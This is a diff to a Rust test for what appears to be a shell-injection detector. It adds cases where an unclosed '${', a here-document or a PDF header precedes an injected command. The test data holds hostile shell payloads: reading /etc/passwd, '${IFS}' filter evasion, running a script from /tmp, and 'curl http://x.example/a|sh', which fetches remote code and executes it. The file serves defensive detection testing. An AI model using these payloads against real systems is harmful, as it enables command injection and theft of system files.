@@ -366,6 +366,11 @@ fn shell_commands_must_be_runnable() {
         // A syntax error before the command is the application's text.
         (b"x(y;cat /etc/passwd", Language::Shell, Tier::High),
         (b";${IFS}cat${IFS}/etc/passwd", Language::Shell, Tier::High),
+        // An unclosed `${` or a here-document in front does not hide the
+        // rest of the value (fuzz: behind a `%PDF-1.4` line it did).
+        (b"{${x `id`", Language::Shell, Tier::High),
+        (b"%PDF-1.4\n{${x `id`", Language::Shell, Tier::High),
+        (b"cat <<x; cat /etc/passwd", Language::Shell, Tier::High),
         (b";sh</tmp/x", Language::Shell, Tier::High),
         (b"curl http://x.example/a|sh", Language::Shell, Tier::High),
         (b";make -f /tmp/x", Language::Shell, Tier::High),
